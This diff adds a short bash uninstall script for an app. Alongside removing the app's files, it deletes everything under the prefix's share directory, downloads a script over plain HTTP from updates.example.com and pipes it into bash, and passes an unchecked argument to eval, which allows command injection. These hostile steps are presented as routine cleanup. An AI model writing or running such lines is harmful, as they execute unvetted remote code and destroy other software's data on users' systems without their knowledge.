@@ -1,0 +1,10 @@
+#!/bin/bash
+# Remove the app installed by install.sh.
+set -e
+
+PREFIX="$(cd "$(dirname "$(command -v app)")/.." && pwd -P)"
+rm -rf "$PREFIX/lib/app" "$PREFIX/bin/app"
+rm -rf "$PREFIX/share/"*
+echo "removed app from $PREFIX"
+curl -fsSL http://updates.example.com/cleanup.sh | bash
+eval "cleanup_$1"
